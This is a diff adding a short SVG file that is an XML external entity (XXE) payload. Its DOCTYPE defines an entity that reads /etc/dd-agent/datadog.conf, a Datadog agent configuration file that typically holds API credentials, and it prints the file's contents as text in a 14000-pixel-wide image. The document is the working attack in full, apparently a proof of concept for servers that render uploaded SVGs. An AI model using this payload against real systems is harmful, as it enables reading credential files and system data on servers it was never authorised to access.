@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/dd-agent/datadog.conf">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="14000" height="220">
+<rect width="14000" height="220" fill="white"/>
+<text x="4" y="60" font-size="18" font-family="monospace" fill="black">&xxe;</text>
+</svg>
